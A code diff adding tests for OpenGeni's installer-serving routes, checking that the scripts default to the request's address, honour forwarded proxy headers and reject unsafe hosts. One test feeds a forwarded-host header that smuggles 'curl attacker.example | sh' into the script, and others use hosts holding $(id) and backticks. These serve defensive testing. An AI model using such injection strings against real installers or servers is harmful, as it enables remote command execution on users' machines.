@@ -4,6 +4,7 @@ import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { fileURLToPath } from "node:url";
 import { createApp } from "../src/app";
+import { installRequestOrigin } from "../src/routes/install";
 import type { AppDependencies } from "../src/app";
 import { testSettings } from "@opengeni/testing/settings";
 import type { Settings } from "@opengeni/config";
@@ -84,20 +85,124 @@ describe("get.<domain> install routes", () => {
     expect(body).not.toContain("$OpengeniApiDefaultUrl = 'https://app.opengeni.ai'");
   });
 
+  // The committed scripts keep the managed application as their default, so a
+  // copy run from a checkout or a release archive still works on its own.
   test("standalone installers use the managed application for scripts, assets and enrollment", async () => {
-    const settings = testSettings({ publicBaseUrl: undefined });
-    const res = await appFor(settings).request("/install.sh");
-    const body = await res.text();
+    const installDir = new URL("../../../agent/install/", import.meta.url);
+    const body = await readFile(new URL("install.sh", installDir), "utf8");
     expect(body).toContain('OPENGENI_INSTALL_DEFAULT_BASE_URL="https://app.opengeni.ai"');
     expect(body).toContain("curl -fsSL https://app.opengeni.ai/install.sh | sh");
     expect(body).toContain('OPENGENI_API_DEFAULT_URL="https://app.opengeni.ai"');
-    const windows = await appFor(settings).request("/install.ps1");
-    const windowsBody = await windows.text();
+    const windowsBody = await readFile(new URL("install.ps1", installDir), "utf8");
     expect(windowsBody).toContain("$OpengeniApiDefaultUrl = 'https://app.opengeni.ai'");
     expect(windowsBody).toContain("$OpengeniInstallDefaultBaseUrl = 'https://app.opengeni.ai'");
     expect(windowsBody).toContain("irm https://app.opengeni.ai/install.ps1 | iex");
     expect(body).not.toContain("get.opengeni.ai");
     expect(windowsBody).not.toContain("get.opengeni.ai");
+  });
+
+  // A deployment with no OPENGENI_PUBLIC_BASE_URL must not serve that default:
+  // a machine installed from it would enroll against the hosted service.
+  describe("without a public base URL", () => {
+    const settings = testSettings({ publicBaseUrl: undefined });
+
+    test("the served installers default to the address the request reached", async () => {
+      const res = await appFor(settings).request(
+        "http://opengeni.internal.example:8000/install.sh",
+      );
+      expect(res.status).toBe(200);
+      const body = await res.text();
+      expect(body).toContain(
+        'OPENGENI_INSTALL_DEFAULT_BASE_URL="http://opengeni.internal.example:8000"',
+      );
+      expect(body).toContain('OPENGENI_API_DEFAULT_URL="http://opengeni.internal.example:8000"');
+      expect(body).not.toContain('DEFAULT_BASE_URL="https://app.opengeni.ai"');
+      expect(body).not.toContain('API_DEFAULT_URL="https://app.opengeni.ai"');
+      // Built from request headers a shared cache does not key on.
+      expect(res.headers.get("cache-control")).toBe("no-store");
+
+      const windows = await appFor(settings).request("http://[::1]:8000/install.ps1");
+      const windowsBody = await windows.text();
+      expect(windowsBody).toContain("$OpengeniInstallDefaultBaseUrl = 'http://[::1]:8000'");
+      expect(windowsBody).toContain("$OpengeniApiDefaultUrl = 'http://[::1]:8000'");
+      expect(windowsBody).not.toContain("DefaultBaseUrl = 'https://app.opengeni.ai'");
+      expect(windowsBody).not.toContain("ApiDefaultUrl = 'https://app.opengeni.ai'");
+      expect(windows.headers.get("cache-control")).toBe("no-store");
+    });
+
+    test("a TLS-terminating proxy's forwarded scheme and host name the public address", async () => {
+      const res = await appFor(settings).request("http://opengeni-api:8000/install.sh", {
+        headers: {
+          "x-forwarded-proto": "https",
+          "x-forwarded-host": "Opengeni.Example.com, inner.example",
+        },
+      });
+      const body = await res.text();
+      expect(body).toContain('OPENGENI_INSTALL_DEFAULT_BASE_URL="https://opengeni.example.com"');
+      expect(body).toContain('OPENGENI_API_DEFAULT_URL="https://opengeni.example.com"');
+    });
+
+    test("a fully qualified name with a trailing dot is kept, directly and forwarded", async () => {
+      const direct = await appFor(settings).request("http://install.example.test./install.sh");
+      expect(direct.status).toBe(200);
+      expect(await direct.text()).toContain(
+        'OPENGENI_API_DEFAULT_URL="http://install.example.test."',
+      );
+
+      const forwarded = await appFor(settings).request("http://opengeni-api:8000/install.ps1", {
+        headers: {
+          "x-forwarded-proto": "https",
+          "x-forwarded-host": "install.example.test.:8443",
+        },
+      });
+      expect(forwarded.status).toBe(200);
+      const forwardedBody = await forwarded.text();
+      expect(forwardedBody).toContain(
+        "$OpengeniApiDefaultUrl = 'https://install.example.test.:8443'",
+      );
+      expect(forwardedBody).not.toContain("opengeni-api");
+    });
+
+    test("a host that is not a plain hostname is never written into a script", async () => {
+      // A forwarded host with shell syntax is ignored for the request's own host.
+      const forwarded = await appFor(settings).request("http://127.0.0.1:8000/install.sh", {
+        headers: { "x-forwarded-host": 'evil.example"; curl attacker.example | sh; "' },
+      });
+      const forwardedBody = await forwarded.text();
+      expect(forwardedBody).toContain('OPENGENI_API_DEFAULT_URL="http://127.0.0.1:8000"');
+      expect(forwardedBody).not.toContain("attacker.example");
+
+      // The URL parser accepts `$()` and backticks in a host; the installer does not.
+      for (const host of ["a$(id).example", "a`id`.example", "a'b.example"]) {
+        expect(installRequestOrigin(new Request(`http://${host}/install.sh`))).toBeNull();
+        for (const path of ["/install.sh", "/install.ps1"]) {
+          const refused = await appFor(settings).request(`http://${host}${path}`);
+          expect(refused.status).toBe(400);
+          const refusedBody = await refused.text();
+          expect(refusedBody).toContain("OPENGENI_PUBLIC_BASE_URL");
+          expect(refusedBody).not.toContain("app.opengeni.ai");
+        }
+      }
+    });
+
+    test("files without address defaults are served as before", async () => {
+      for (const path of ["/uninstall.sh", "/opengeni-agent-minisign.pub"]) {
+        const res = await appFor(settings).request(`http://a$(id).example${path}`);
+        expect(res.status).toBe(200);
+        expect(res.headers.get("cache-control")).toBe("public, max-age=300");
+      }
+    });
+  });
+
+  test("a configured public base URL wins over the request and stays cacheable", async () => {
+    const res = await appFor(testSettings({ publicBaseUrl: "https://cp.example.com" })).request(
+      "http://opengeni-api:8000/install.sh",
+      { headers: { "x-forwarded-host": "other.example", "x-forwarded-proto": "http" } },
+    );
+    const body = await res.text();
+    expect(body).toContain('OPENGENI_API_DEFAULT_URL="https://cp.example.com"');
+    expect(body).not.toContain("other.example");
+    expect(res.headers.get("cache-control")).toBe("public, max-age=300");
   });
 
   test("GET /install.ps1 serves the Windows installer", async () => {
